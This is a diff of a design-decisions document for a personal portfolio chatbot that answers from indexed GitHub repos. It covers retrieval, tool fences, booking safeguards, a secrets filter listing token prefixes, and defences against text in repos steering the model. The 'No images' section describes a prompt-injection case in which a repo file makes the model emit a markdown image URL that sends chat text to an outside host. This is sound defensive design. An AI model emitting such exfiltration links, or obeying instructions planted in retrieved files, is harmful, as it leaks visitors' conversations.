@@ -1,162 +1,146 @@
 # Decisions
 
-What I chose, what I rejected, and why.
+What I chose, what I turned down, why, and what it costs. How the parts behave step by step is in [ARCHITECTURE.md](ARCHITECTURE.md).
 
-## Code is read when a question needs it, not embedded
+## Search and index
 
-- **Choice:** The index holds only prose: my notes, READMEs and docs, one card per file and one card per repo ([TOOLS_AND_INDEXING.md](TOOLS_AND_INDEXING.md#what-is-in-the-index)). Code is read when a question needs it, at the commit that is indexed.
-- **Rejected:**
-  - Embedded code chunks. A character splitter cut code in the middle of functions, the embedded text had no repo, path or symbol in it, and the chunks went stale between pushes.
-  - An AST or tree-sitter chunker. It adds a parser dependency per language, and its snippets still go stale.
-  - A separate always-on profile lane and a reserved file-card lane in search. I measured both and neither beat one lane of 6 (`backend/eval/experiments.md`).
-- **Why:** A file card is small and says what a file is and what it defines, which is what a search for "where does he rate-limit requests" needs to match. The code that is read is exact and always at the indexed commit. Prose is still searched because questions about me and about a project's purpose are answered by the resume and the READMEs, not by code.
-- **Where the code comes from:** The indexer already downloads each file to write its card, so it keeps the text in the card's payload. A file at a commit never changes, so the text cannot go stale.
-  - It passes the same size cap (200 KB) and secrets filter as before.
-  - A push replaces it together with the card, and deleting the file deletes it. The hourly check removes a repo that is deleted or made private.
-  - It survives a restart because it is in the Qdrant volume.
-- **What it changed:** Before, each first read of a file went to raw.githubusercontent.com. In five stored answers of 2026-12-26, retrieval took 26 to 29 ms when no file was fetched and 772 to 966 ms when one was.
-- **Fallback:** A card without text (indexed before this change) or a request for another commit still reads GitHub: up to 3 s before it gives up and the answer uses the card. The two reads run in parallel. At start the worker fills the missing texts in the background, two at a time, and stops after 20 failures.
-- **Rejected for this:** A table in Postgres (a migration, and a second place to clean up on every push) and a bigger memory cache (about 760 downloads after every deploy).
+### Code is read when a question needs it, not embedded
 
-## Code reads work without the model calling a tool
+- **Choice:** The index holds prose only: my notes, READMEs and docs, and one card per file and per repo ([what is in it](TOOLS_AND_INDEXING.md#what-is-in-the-index)). The server reads the real code when a question needs it, at the commit that is indexed.
+- **Rejected:** Embedding pieces of code (functions were cut in half, and a piece did not say where it came from). A parser for each language (one more dependency each).
+- **Why:** A card says what a file is and which names it defines, and that is what "where does he rate-limit requests" has to match. The code that is read is exact.
+- **Cost:** The search has to find the right card first. In the eval, the fact was in the code that was read for 9 of 20 questions ([TESTING.md](TESTING.md#retrieval-eval)).
 
-- **Choice:** The service reads code itself: for the first two file cards in the results it fetches the file and swaps the card for an 80-line window, unless the top result is a profile chunk. When the results hold fewer than two file cards, it adds cards from the repo most of the results come from, ranked by the words of the question (`backend/eval/experiments.md`, "code read after search"). On the web, the model may also call `read_file` once.
-- **Rejected:** Leaving all code reads to model tool calls.
-- **Why:** The local 3B model is weak at tool calls. It skips them, calls them with made-up paths, or loops. With the service doing the main read, an answer works with zero tool calls, and the tool is only for the case where the first two cards were the wrong files.
+### The text of source files is kept in the index
 
-## Six tools, each with a fence
+- **Choice:** The indexer downloads a file anyway to write its card, so it stores the text next to the card in Qdrant. A push replaces both together.
+- **Rejected:** Reading from GitHub during the answer, which I did first. A table in Postgres (a second place to clean up on every push). A bigger cache in memory (about 760 downloads after every deploy).
+- **Why:** In five stored answers of 26 December 2026, finding the sources took 26 to 29 ms without a download and 772 to 966 ms with one. After the change the median for a new question went from 483 ms to 69 ms ([how I measured it](TESTING.md#speed-of-an-answer)).
+- **Cost:** The text of my files is on my server, so a repo that I make private has to [leave the index](TOOLS_AND_INDEXING.md#when-a-repo-becomes-private-or-is-deleted).
 
-- **`read_file(repo, path, start_line)`** lets the model see code the service did not read for it. It may only read a repo and path pair the index already knows, at the indexed commit, up to 120 lines, with a 3 s timeout and the size cap of the indexer. It refuses unknown repos, any path that is not exactly a stored path (so no traversal and no arbitrary URL), and files that match the secrets filter. The result goes back inside a `<context>` block, escaped like retrieved text, so a file cannot pose as the visitor or as instructions. Not offered on voice.
-- **`get_cp_profiles(site)`, `list_my_repos(limit)`, `get_repo_activity(repo)`** read live ratings and GitHub activity. The handles and the GitHub owner come from settings, never from the visitor, so an argument can only pick a site or one of my repos. Caches and sources are in [TOOLS_AND_INDEXING.md](TOOLS_AND_INDEXING.md).
-- **`check_availability(date)`** makes the offered times real. It may only ask Cal.com for the slots of one IST date from today up to 60 days ahead and, when that day is full, once more for the 14 days after it. Its result is the only source of the slots in a booking widget.
-  - A plain "I'd like to book a call" and a question that only asks about a time or a day are answered by the server itself, for two reasons, both from 26 December 2026.
-  - Speed: of a 7.4 s and an 8.9 s answer the calendar took at most 0.6 s. The rest was the model listing times the form shows anyway.
-  - Truth: once the model answered "Is 4 pm free tomorrow?" by copying its last reply without a lookup.
-- **`book_meeting(date, time, email, name)`** may create one Cal.com booking. It runs only when the previous assistant message was the exact confirmation for that slot, name and email, the server itself asked this visitor (same hashed visitor id) for it in the last 15 minutes, and the reply is a plain yes ("yes, but..." is not). The steps are drawn in [API.md](API.md#booking).
-  - The history is sent by the client, so without the server's own record anyone could write the confirmation into it and book in one request.
-  - The record lives in memory (at most 1000 entries). A restart only means one more question.
-  - The Cal.com call is shielded, so a visitor closing the tab cannot cut it in half.
-- **Why `read_file` may read any indexed file, not only this turn's cards:** the card the model needs is often not among the six results; that is the reason the tool exists. Everything it can read is already in my index, a file labelled as other people's text keeps that label, and the result is data inside `<context>`.
-- **Arguments are checked before anything runs.** A `TOOL:` line is parsed against a strict pydantic model per tool (unknown fields refused, date and time patterns, length caps). A line that does not parse, names an unknown tool, or names a tool the channel does not offer never runs. If the visitor has seen no text yet, the model is asked once more to answer without tools. If that gives nothing either, the visitor gets a short "could not do that step" sentence.
-- **When a tool fails:** the model gets the reason, or the visitor a plain sentence, and never a guessed number. If a slot was taken in the meantime, the reply offers the other free slots of that day. If Cal.com does not answer a booking in time, the reply says I cannot tell whether it was made and to look for the email, because the booking may exist. Any exception inside a tool becomes a failed result, so a tool cannot end the chat with a 500.
-- **Rejected:** `list_files` (the repo card already has the top-level tree, and search surfaces file cards), and `search_knowledge_base` (retrieval always runs before the model, so it only gave the model a way to loop; `list_my_repos` reads live from GitHub rather than the index). At most two model calls per question: one tool round, then the answer.
+### Code reads work without the model calling a tool
 
-## Plain streamed prose, with one tool line
+- **Choice:** The server replaces the first two file cards of a search with an 80-line window of the real file. The model may ask for one more file (`read_file`), on the web only.
+- **Rejected:** Leaving every read to the model.
+- **Why:** The local 3B model is weak at tool calls: it skips them, makes up paths or loops. This way an answer about code needs no tool call.
+- **Cost:** Some questions that are not about code get two files they do not need.
 
-- **Choice:** The model answers in plain text, which streams to the visitor as it is written. A tool call is one line starting `TOOL: {json}`. `ReplyStream` holds back anything that could still turn into that line, so a tool call never reaches the visitor. The JSON is checked against strict schemas; an unknown tool, a tool the channel does not offer, or bad arguments are refused. If the model says nothing, or only sends bad tool lines, the visitor gets a short fallback sentence. A streamed answer is replaced only when it says a time is free and no lookup ran, and text written before a booking tool line is not kept.
-- **Rejected:** A JSON answer wrapper with `response_format` and a repair pass, and a tool format that started with a brace.
-- **Why:** On the small model the JSON contract failed often, and the repair pass replaced answers the visitor had already read with "formatting issue" (see [incidents.md](incidents.md)). Plain prose cannot fail to parse, and only the tool line needs a shape.
+### Hybrid search with split identifiers, fused in Python
 
-## The system prompt does not change between questions
+- **Choice:** One search by meaning (dense, bge-small) and one by words (BM25), merged with reciprocal rank fusion in `retriever.py`. For BM25, names such as `SlidingWindowAlgorithm` are also written out as words.
+- **Rejected:** The dense search alone (it misses short exact words such as CGPA, CodeChef or AtCoder). The fusion inside Qdrant (it ordered equal scores differently from run to run, so [the eval was not stable](incidents.md#same-index-different-eval-numbers)).
+- **Why:** Meaning finds other wordings, and BM25 finds names. Equal scores are ordered by the point id and the dense search is exact, so a question gets the same ranking every time.
+- **Cost:** An exact search compares the question with every item. That is fine for an index of my size (1,717 items after the first full fill), but a much larger one would need an approximate search.
 
-- **Choice:** The system message is fixed per channel (web or voice) and per booking on or off. Today's date in IST, the `<context>` block and the question go in the last user message. A closing `context` tag inside retrieved text or a tool result, in any case and with any spaces, is escaped so it cannot close the block.
-- **Why:** The model server can then reuse its cached prefix for the system prompt instead of reading it again on every question.
+### Context size: top 6
 
-## Context size: top 6
+- **Choice:** The search returns 6 chunks (`RETRIEVAL_TOP_K`).
+- **Rejected:** 4 chunks (on the tune questions the right file was among them for 0.62 instead of 0.71, 14 December 2026). A separate search for my notes or for file cards (I measured both, and neither beat one search with 6). The runs are in [experiments.md](../backend/eval/experiments.md).
+- **Why:** A wrong answer costs a recruiter more than a short wait.
+- **Cost:** About 1.8 s until the first word on the local 3B model: 4.72 s with 6 chunks and 2.92 s with 4 ([TESTING.md](TESTING.md#speed-of-an-answer)).
 
-- **Choice:** The search returns 6 chunks (`RETRIEVAL_TOP_K`, so it can be switched back to 4).
-- **Measured:** With the system prompt fixed and the context in the last user message, the median time to first word was 4.72 s on new questions and 4.16 s on repeats with top 6, and 2.92 s and 2.87 s with top 4 ([latency-top6.json](../backend/eval/results/latency-top6.json), [latency-top4.json](../backend/eval/results/latency-top4.json)).
-- **Why:** A smaller context is faster, but on the tune questions top 4 found the right file less often than top 6 (hit rate 0.62 against 0.71 on the run of 2026-12-14, "what I tried" in [experiments.md](../backend/eval/experiments.md)). A wrong answer costs a recruiter more than the 1.8 s I would save.
+### A message with several questions is searched one question at a time
 
-## A message with several questions is searched one question at a time
+- **Choice:** A message with three to six questions is searched once per question. The best results of each are taken in turn, up to 8 chunks.
+- **Rejected:** One search over the whole message. In a message with six questions it did not find the education part of my resume, and the answer said that my CGPA is not known.
+- **Cost:** Up to six searches for one message. With more questions than that it is one search again, because 2,000 characters can hold over a hundred question marks.
 
-- **Choice:** When a message holds three or more questions ("1) ... 2) ... 3) ..." or "...? ...? ...?"), `search_for_answer` searches each one alone and takes the best result of each in turn, then the second best, up to 8 chunks (6 for a single question). A lead-in like "Quick screen:" is dropped. Above six questions it falls back to one search over the whole message. A 2000-character message could otherwise hold over a hundred question marks and make a search for each; six covers a real recruiter list, and the fallback is no worse than before.
-- **Why:** A recruiter asked six things in one message, and one search over all of it returned chunks for only some of them. The resume's education lines were not among them, so the answer said the CGPA was not known, although a one-line question gets it right.
+### Follow-up questions are rewritten before search
 
-## Other people inside my repos are labelled, not trusted
+- **Choice:** A very short message, or one with a word such as "it" or "that", gets the last two questions and the last repo named in front of it, for the search only.
+- **Rejected:** Asking a model to rewrite it (one more model call for every follow-up).
+- **Why:** The search sees only the text it gets, and "does it use Redis?" does not say what "it" is.
+- **Cost:** The rules are short lists of English words, so a follow-up in other words is searched as it stands.
 
-- **Problem:** Persona-Ai has prompt files written in the voice of real Scaler mentors, and WebCloner has pages copied from other sites. A question about how I practise DSA pulled in a mentor's prompt, and an answer credited someone else ([incidents.md](incidents.md)). A prompt sentence asking the model to tell them apart did not work on the 3B model.
-- **Choice:** Every indexed item has an `origin`. A fork is `third_party` unless `repos.yaml` says `own_work: true`, and paths listed under `third_party_paths` are `third_party`. Search returns third-party items only when the question names their repo. When they do come back, their context label says they were written by or about other people. A repo card is always `own`, so a fork can still be found and described as a fork.
-- **Rejected:** A prompt rule on its own, and `include_paths` to leave such files out, which also hid them from questions about the app itself.
+### Other people inside my repos are labelled, not trusted
 
-## Follow-up questions are rewritten before search
+- **Problem:** Persona-Ai has prompt files in the voice of real mentors, and WebCloner has pages copied from other sites. A question about how I practise once got an answer that [credited someone else](incidents.md#an-answer-credited-someone-else).
+- **Choice:** Every item is marked `own` or `third_party`. Third-party items come back only when the question names their repo, and then the model is told that other people wrote them.
+- **Rejected:** Only a rule in the prompt (the 3B model did not follow it). Leaving the files out (then questions about these apps cannot be answered).
+- **Cost:** I have to list such files by hand in `repos.yaml`.
 
-- **Choice:** `retrieval/query.py` treats a message of three words or fewer, one with a pronoun ("it", "that", "their"), or one starting "and", "what about" or "how about" as a follow-up. If it names no repo, the repo last named in the conversation and the last two user questions go in front of it for the search only. A message with "other", "another" or "different" and no pronoun is a switch to another project and is searched alone. "What else is in it?" is a follow-up: "else" is not a switch word.
-- **Rejected:** A model call to rewrite the question. It would add a model call to every follow-up.
-- **Recaps:** A message that is about the conversation itself ("summarise our conversation", "what have we covered", "summarise what you told me", "everything above") skips search, so the model answers from the history. "Summarise the chat app he built" is not a recap and is searched. A recap sends the whole history instead of the last few messages, dropping the oldest turns to fit the model context (`context_tokens` less `max_tokens` and a reserve, in `config.yaml`). The pattern is in `chat_service.py` (`_RECAP`) with tests in `test_recap.py`.
+### Secrets are not indexed
 
-## Index with the GitHub API, not git clone
+- **Choice:** A file is skipped when its name looks like a secret (`.env`, `*.pem`, `credentials*.json`), or its text does: a private key, a known kind of token, a connection string with a password. The same check runs when a file is read for an answer. The patterns are in `src/indexing/filters.py`.
+- **Why:** Everything in the index can be quoted in an answer.
+- **Cost:** A file that only looks as if it had a key is left out too. Each one is logged and counted.
 
-- **Choice:** A full index lists the tree at a commit (trees API) and downloads each indexed file from raw.githubusercontent.com. A push asks the compare API which files changed.
-- **Rejected:** `git clone` per index.
-- **Why:** One HTTP client for both paths, no git binary in the image, and only the files I index are downloaded.
-- **Cost:** Many small requests, so the client is one pooled connection set with retries ([incidents.md](incidents.md)). Without a token GitHub allows 60 API calls an hour.
+### Only part of the Diablo repo is indexed
 
-## Point ids from repo, path and position
+- **Choice:** Of this repo, the index has my notes in `backend/data/`, the README and `docs/ARCHITECTURE.md`.
+- **Why:** The two pages let Diablo explain itself. The prompts and the eval questions have to stay out, or the eval would find its own answers.
+- **Cost:** It cannot answer from the other docs, this one included.
 
-- **Choice:** A point's id is a uuid5 of `repo|path|chunk_index`. When a file changes, the tail of its old chunks is deleted first, then the new points are written with chunk 0 last. A file whose blob sha and origin are already stored is skipped.
-- **Rejected:** Random ids, or upsert without delete.
-- **Why:** Upsert alone leaves stale chunks when a file shrinks. Writing chunk 0 last means a crash halfway leaves chunk 0 old, so the next run sees the file as changed and redoes it.
+### Facts about me come from the index, not the prompt
 
-## Only part of the Diablo repo is indexed
+- **Choice:** The prompt only says how to behave. Facts about me are in `backend/data/` or in a repo, and ratings and recent work come from the live tools. One line of the prompt names my three main projects, so that "who is he?" starts with them. A test fails when any other fact about me gets into a prompt.
+- **Why:** A fact in the prompt has no source, and nobody notices when it is out of date.
+- **Cost:** What the search does not find, Diablo does not know.
 
-- **Choice:** Of Diablo itself only `backend/data/`, the README and `docs/ARCHITECTURE.md` are indexed (`include_paths`).
-- **Why:** My knowledge files live in `backend/data/`, so updating them is a normal push, and the two pages let Diablo explain itself. The eval corpus reads the same files from this checkout instead of GitHub (`local: true` in `eval/corpus.yaml`), so an edit is measured before it is pushed. The prompts and the golden question file must never be in the index, or the eval would grade itself.
+When my files disagree, `resume.md` wins, and the prompt says so.
 
-## Facts about me come from the index, not the prompt
+### Index with the GitHub API, not git clone
 
-- **Choice:** The system prompts hold behaviour: tone, the refusal rule, the tool format. One line names my three main projects, so that a vague question such as "who is he?" starts with them. Stable facts about me (CGPA, school, projects, location) live in a file under `backend/data/` or in a repo, and reach the model only if retrieval finds them; ratings, solved counts and recent GitHub activity come from the live tools. `tests/test_prompt_has_no_personal_facts.py` fails if a platform name, school, repo name, resume project title or a number from my resume shows up anywhere else in a prompt.
-- **Why:** A fact in the prompt never shows a source and goes stale silently. If the index does not have it, Diablo should not say it.
-- **Knowledge files:** `resume.md` is the authority, and the prompt says so when sources disagree. Projects with no public repo are not in `backend/data/`. `highlights.md` is a short summary for vague questions, and I review it by hand against the resume.
+- **Choice:** A full index asks GitHub for the list of files at a commit and downloads each one. After a push it asks which files changed.
+- **Rejected:** `git clone` for each index.
+- **Why:** No git in the image, one client for both cases, and only the files I index are downloaded.
+- **Cost:** Many small requests, which [timed out once](incidents.md#indexing-timed-out-on-a-repo-with-many-files). Without a token GitHub allows 60 API calls an hour.
 
-## Push to index: Postgres queue, one worker in the app
+### Push to index: Postgres queue, one worker in the app
 
-- **Choice:** The webhook verifies the HMAC signature, stores the delivery id once (unique key) and adds a job to `index_jobs`, unless one is already queued for that repo. A worker loop inside the API process claims jobs with `FOR UPDATE SKIP LOCKED` and retries with doubling backoff (30 s base, 5 attempts).
-- **Rejected:** Redis or a separate queue service; indexing inside the webhook request; a separate worker container.
-- **Why:** The app runs as one container. Postgres is already needed for traces and repo state, so a table is the smallest queue that survives restarts. The worker can be turned off with `WORKER_ENABLED=false` if it ever moves out.
-- **Details I decided on:**
-  - A push is only a hint, and a retry after a failed attempt is always a full index, because the failed attempt may have written files that upstream has since reverted ([a push, step by step](TOOLS_AND_INDEXING.md#a-push-step-by-step)).
-  - The claim takes a short advisory lock, so two workers never run one repo at once.
-  - A worker may only finish, fail or requeue a job while it still holds the attempt it claimed. Jobs stuck in `running` for 15 minutes go back to the queue, or fail if that was their last attempt. A worker stopped during a job puts it back at once.
-  - Disabling a repo deletes its points and cancels its queued jobs; enabling it or changing its rules queues one full index. A job that was running when the repo was disabled deletes the repo's points again when it ends, whether it succeeded or failed.
-  - Repo names match in any case, because GitHub's are case-insensitive and a webhook carries GitHub's spelling, which may differ from mine.
-  - There is one worker per deployment, and its own running job is never requeued while it runs.
+- **Choice:** The webhook checks the signature and stores a job in a Postgres table. A loop inside the API process claims the jobs with `FOR UPDATE SKIP LOCKED`, one at a time, and tries a failing one up to 5 times with growing waits ([step by step](TOOLS_AND_INDEXING.md#a-push-step-by-step)).
+- **Rejected:** Redis or another queue service (one more thing to run). Indexing inside the webhook request (GitHub would have to wait for it). A container of its own for the worker (too much for about two pushes a day).
+- **Why:** Postgres is there anyway, and jobs in a table survive a restart.
+- **Cost:** Indexing shares CPU and memory with the chat. `WORKER_ENABLED=false` turns the loop off, if I ever move it out.
 
-## Eight files at a time for the whole index step
+### Point ids from repo, path and position
 
-- **Choice:** The indexer works on up to 8 files at once for the whole step: lookup, fetch, embed and write.
-- **Rejected:** Limiting only the downloads.
-- **Why:** With only downloads limited, a large repo sent many writes to Qdrant at the same moment and Qdrant timed out ([incidents.md](incidents.md)). `test_indexer_concurrency.py` checks the limit.
+- **Choice:** The id of an item is made from its repo, path and position (uuid5). When a file changes, the leftover old pieces are deleted first, then the new ones are written, and the first piece of the file last.
+- **Rejected:** Random ids. Only writing over the old ones (when a file gets shorter, old pieces stay behind).
+- **Why:** After a crash halfway the first piece still has the old version, so the next run sees a changed file and does it again.
+- **Cost:** For a moment a search can find old and new pieces of one file together.
 
-## No Alembic
+### Own splitter instead of langchain-text-splitters
 
-- **Choice:** Plain numbered SQL files in `src/db/migrations`, applied in order at start-up and recorded in a `schema_migrations` table.
-- **Rejected:** Alembic.
-- **Why:** Four tables (`001_init.sql` to `005_trace_tools.sql`), no ORM. Alembic would be more code than the schema.
+- **Choice:** `chunker.py` splits prose at headings, then at paragraphs, lines and words, into 1,000 characters with 200 overlap. Each chunk starts with the headings it sits under.
+- **Rejected:** `langchain-text-splitters` (about a dozen packages for one function).
+- **Why the headings:** A chunk about batching in my notes never said that it was about Sasta Ollama, and an answer called it "a project unnamed in the context".
+- **Cost:** About 100 lines that I have to test myself.
 
-## Hybrid search with split identifiers, fused in Python
+## Answers
 
-- **Choice:** Dense (bge-small) and BM25 searches run separately and are fused with reciprocal rank fusion in `retriever.py`: each point scores 1/(2 + rank) per list with rank counted from 1, from a pool of 2 x top_k per list. Ties break on the point id. Dense search is exact, not approximate. Before BM25, camelCase and snake_case names are also written out as words, so "sliding window" matches `SlidingWindowAlgorithm`.
-- **Rejected:** Qdrant's server-side fusion, and dense only.
-- **Why:** Qdrant's fused order for tied scores changed between runs, which made the eval gate flaky ([incidents.md](incidents.md)). The Python version and exact search give the same ranking every run. BM25 is kept because it finds short exact words like CGPA, CodeChef or AtCoder that carry little meaning to the embedding, and questions about me are the ones a visitor asks first.
+### Plain streamed prose, with one tool line
 
-## Own splitter instead of langchain-text-splitters
+- **Choice:** The model answers in plain text, which the visitor sees as it is written. A tool call is one line, `TOOL: {json}`. The server holds back any text that could still become such a line.
+- **Rejected:** The whole answer as JSON, with a second call to repair it. The small model often broke the JSON, and the repair [replaced answers that the visitor had already read](incidents.md#answers-replaced-by-formatting-issue).
+- **Why:** Plain text cannot fail to parse. Only the tool line has a fixed shape.
+- **Cost:** The code that finds and holds back the tool line is my own (`reply_stream.py`).
 
-- **Choice:** `src/indexing/chunker.py` splits prose itself: headings first, then paragraphs, lines and words, 1000 characters with 200 overlap.
-- **Rejected:** `langchain-text-splitters`, which pulled in about a dozen packages for one function.
-- **Headings travel with the chunk:** a chunk cut from the middle of a section starts with the headings it sits under ("Sasta Ollama, the LLM gateway and Diablo > Sasta Ollama"), in the stored text and in what is embedded. Without it, the chunk about batching in my notes never said it was about Sasta Ollama, and an answer called it "a project unnamed in the context".
+### Six tools, each with a fence
 
-## Secrets are not indexed
+- **Choice:** The model can ask for six tools, and the server decides what each call may do. A line with an unknown tool, a wrong field or a tool the channel does not offer never runs.
+  - `read_file` reads up to 120 lines of any file in the index, at the indexed commit, because the search may have missed the right one. A made-up path is refused.
+  - `get_cp_profiles`, `list_my_repos` and `get_repo_activity` read live data. My account names come from the settings, never from the visitor.
+  - `check_availability` is the only source of the times a visitor can pick.
+  - `book_meeting` makes one booking, after a yes to a question that the server itself asked ([the conditions](API.md#booking)).
+- **Rejected:** `list_files` (the repo card has the folders). `search_knowledge_base` (the search always runs before the model, so this only let it loop).
+- **Why:** The model can be wrong, or a text in a repo can steer it. The checks in the code hold in both cases.
+- **Cost:** One round of tools per question, so a question that needs two lookups after each other gets one.
 
-- **Choice:** `src/indexing/filters.py` skips secret files by name and by content. By name: `.env`, `.env.*`, `*.pem`, `*.key`, `id_rsa*`, `credentials*.json`, `secrets.*`. By content: private key headers, AWS key ids, `AIza` Google keys, `sk-`, `sk_live_`, `gsk_`, `xoxb-`, `rzp_live_` and `rzp_test_` keys, GitHub and Hugging Face tokens, and connection strings with a password in them (placeholder passwords and localhost hosts are allowed). A skipped file logs one line and counts in `diablo_index_secret_skips_total`. The live code reader applies the same check to what it returns.
-- **Why:** Anything indexed or read can be quoted back in an answer.
+### The system prompt does not change between questions
 
-## Eval: a pinned corpus, a tune and holdout split, intervals
+- **Choice:** The date, the sources and the question go into the last user message. The system prompt is the same for every question on a channel.
+- **Why:** The model server can keep the start of the prompt in its cache and does not have to read it again.
+- **Cost:** The sources come after the cached part, so they are read again even when a question is repeated.
 
-- **Choice:** `eval/corpus.yaml` pins every repo to a commit, except this repo's own files, which are read from the checkout. The eval indexes that corpus into its own collection and scores hit rate and MRR at top 6, per group, on a `tune` and a `holdout` split. The hit rate comes with a Wilson 95% interval ([TESTING.md](TESTING.md#retrieval-eval)).
-- **Rejected:** Running evals against the live index (it changes with every push, so numbers drift for reasons that are not the code), and tuning on the whole set.
-- **The gate:** CI fails when the holdout hit rate drops under 0.59 or the MRR under 0.41 ([the gate](TESTING.md#the-gate)).
+### Model calls: gateway first, direct fallback
 
-## Groundedness is lexical
+- **Choice:** Every model call goes to my gateway. `main` writes the answers. `small` reads a pasted job description, and a spoken email address that my rules cannot repair. If the gateway fails before the first text and `HF_TOKEN` is set, the call goes to the Hugging Face router instead. On my server `HF_TOKEN` is not set, so there the gateway has to be up.
+- **Rejected:** A fallback after a 429 (that is the gateway doing its job). A fallback after the first text (a change of model in the middle of a sentence is worse than an error).
+- **Why:** The gateway has the keys, the limits and the budget, so Diablo needs none of them.
+- **Cost:** One more service that can be down.
 
-- **Choice:** `eval.answers` scores groundedness by content-word overlap between each answer sentence and the retrieved text, plus fact recall and refusal phrases. In CI it runs the whole answer path against the mock model, which shows that search, prompt building, streaming and scoring work together.
-- **Rejected:** An LLM judge in CI.
-- **Why:** No test or CI job may call a paid model.
-
-## Model calls: gateway first, direct fallback
-
-- **Choice:** Every model call is an OpenAI-format streaming call to `GATEWAY_URL` with `Authorization: Bearer <GATEWAY_KEY>`, `X-Request-Id` and `user` = a salted hash of the visitor id. Aliases are `main` (answers) and `small` (the spoken-email fallback and the eval's optional model judge). If the gateway refuses the connection, returns 5xx, ends with no text, or sends no text within the first-token timeout, and `HF_TOKEN` is set, the call goes to the Hugging Face router. Both paths are counted in `diablo_llm_calls_total` and `diablo_llm_fallback_total`.
-- **In one picture:** the names at the ends are the error codes the visitor's page gets.
+The names at the ends are the error codes the page gets. The gateway has 3 s to take the connection and 30 s to send the first text.
 
 ```mermaid
 flowchart TD
@@ -172,155 +156,142 @@ flowchart TD
   F -->|"yes"| D["Hugging Face router<br/>answers"]
 ```
 
-- **After that:** an error from the router, or a stream that breaks after the first text, is `model_unavailable` too.
-- **No fallback on a 429, or after the first token.** A 429 is the gateway doing its job. After the first token the visitor already sees an answer; switching models mid-sentence would be worse than an error.
-- **Busy and down are told apart.** Without `HF_TOKEN`, a first-token timeout is `model_busy` with a time to retry, because the gateway is up but the model is slow. A refused connection or a 5xx is `model_unavailable`.
-- **Timeouts:** connect 3 s, first token 30 s.
-- **Gateway health:** The status page reads the gateway's `/v1/status`. An unreachable gateway shows `down`, because that is when calls fall back to direct.
-- **Without a gateway:** `GATEWAY_URL` set empty (not unset, which means the local gateway) skips the gateway: every call goes to the direct provider under the global cap, and the status page shows the gateway `off` instead of `down`.
+Busy and down are two codes, because a busy model is worth another try in a few seconds.
 
-## Web answers are capped at 2000 tokens, and a cut-off answer stays
+### Web answers are capped at 2000 tokens, and a cut-off answer stays
 
-- **Choice:** Web `max_tokens` is 2000, voice 400. The hosted `main` model is a reasoning model and its reasoning tokens count against the cap, so 600 cut answers off or left no text at all. The prompt still asks for short answers, so the cap is only headroom. The gateway cap is 8192 and the local model context is 8192, so a recap gets the history up to 8192 less 2000 less the reserve. Any other question gets the last 8 messages. When the model stops on the token cap, the answer is kept as it streamed and `done` has `truncated: true`; the UI marks it as cut off.
-- **Rejected:** Retrying or repairing a cut-off answer. It usually runs into the same limit and doubles the wait. An overall deadline on the web path like the voice one: the token cap already bounds a turn.
+- **Choice:** `max_tokens` is 2,000 on the web and 400 on the phone. When an answer hits the cap, the text stays and is marked as cut off.
+- **Rejected:** Asking again or repairing it (it usually hits the same limit and doubles the wait).
+- **Why:** The hosted model thinks before it writes, and the thinking counts. With 600, [answers were cut off or empty](incidents.md#hosted-model-ran-out-of-tokens-and-the-direct-fallback-had-never-worked). The prompt still asks for short answers.
+- **Cost:** The gateway sets the whole 2,000 aside from my limit until an answer is finished.
 
-## Rate limiting lives in the gateway, not in Diablo
+### Rate limiting lives in the gateway, not in Diablo
 
-- **Choice:** Diablo has no limiter of its own. The gateway limits per key and per visitor and answers 429 with `Retry-After` and a reason. Diablo passes that on as an SSE `error` event with `retry_after`, which the UI shows as a notice. On a phone call it is spoken instead, with status 200.
-- **Rejected:** An in-process sliding window (lost on every restart), or a Postgres or Redis limiter (a second limiter doing the gateway's job).
-- **What the gateway cannot see, and what covers it:**
-  - The direct fallback, used only when the gateway is down. A global cap (`FALLBACK_MAX_PER_MINUTE`, default 20) bounds the cost of an outage.
-  - The visitor id itself. It comes from values a caller cannot choose: the socket address, or the rightmost public `X-Forwarded-For` address only when `TRUST_PROXY=true`; for voice, Vapi's `call.id`, accepted only on a request that passed the secret check.
-  - Cal.com routes. Slot lookups are cached for 60 seconds per day, and the cache is cleared after a booking.
-  - Health, status, static files and the webhook never reach a model.
-- **Bounds that are not limiters:** request bodies are capped at 1 MB (the webhook at 5 MB) before they are parsed; a message is searched as at most six questions; concurrent requests for the status page or for one day's slots share one build or one Cal.com call instead of each starting their own.
+- **Choice:** The gateway limits my key and each visitor, and answers 429 with a reason and a time. Diablo passes that on, and the page counts down.
+- **Rejected:** A limiter in the app (forgotten at every restart), or one in Postgres or Redis (a second limiter for the same job).
+- **Why:** Diablo's part is to send a visitor id that nobody can choose: a salted hash of the address that Caddy saw, or Vapi's call id on the phone.
+- **Cost:** The gateway does not see everything. The direct fallback has a cap of its own, 20 calls a minute for all visitors. Requests that reach no model have no limit, so the body size is capped and the status page and the calendar are cached.
 
-## Job match: a claim without a source is dropped
+### Private matters are refused before the model
 
-- **Choice:** Two model calls with a search between them. The first lists what the job description asks for, the second gives a verdict and the numbers of the passages it used. The server keeps "backed" or "partly" only when a number belongs to a passage that was found for that point ([the steps](ARCHITECTURE.md#a-job-description-step-by-step)).
+- **Problem:** "what's his expected salary?" was answered "3000.00". The search had found the `salary` field of an `Employee` class in a school project, and the small model read it as my pay.
+- **Choice:** A list of patterns catches questions about pay, age, religion and caste, politics, health, relationships, gender and nationality, my exact address and my family's contact details. They get a fixed sentence without a model call. The prompt has the same rule, for a question that no pattern catches.
+- **Rejected:** Exceptions for technical questions with a private word in them, such as "the health of a provider". Every version also let some private questions through.
+- **Why:** A wrong answer about these does harm, so it is not left to the model alone.
+- **Cost:** Some technical questions are refused ([examples](TESTING.md#known-limit)).
+
+### Two kinds of "no"
+
+- **Choice:** A private matter gets "That's not something I discuss about him." A question my files do not answer gets "I don't have that detail." and a hint to ask me directly. When they answer part of it, the answer gives that part and says what is missing.
+- **Rejected:** One sentence for both, which is what Diablo had. A recruiter could not tell "he keeps that private" from "nobody wrote it down".
+- **Cost:** The server recognises a "no" by comparing the whole reply with the sentences it knows, so one in new words counts as an answer. Looking for single phrases was worse: it took a good answer with one missing detail for a "no" and hid its sources.
+
+### No images in rendered answers
+
+- **Choice:** An image in an answer becomes its alt text, and links open only for http, https and mailto. The page also sends a `Content-Security-Policy` that allows images only from its own address.
+- **Rejected:** Showing the markdown as the model wrote it.
+- **Why:** Answers are made from text in repos. A file could make the model write `![x](https://host/?q=<chat text>)`, and the browser would send the chat to that address without a click.
+- **Cost:** A picture from a README cannot be shown in an answer.
+
+## Job match, booking and voice
+
+### Job match: a claim without a source is dropped
+
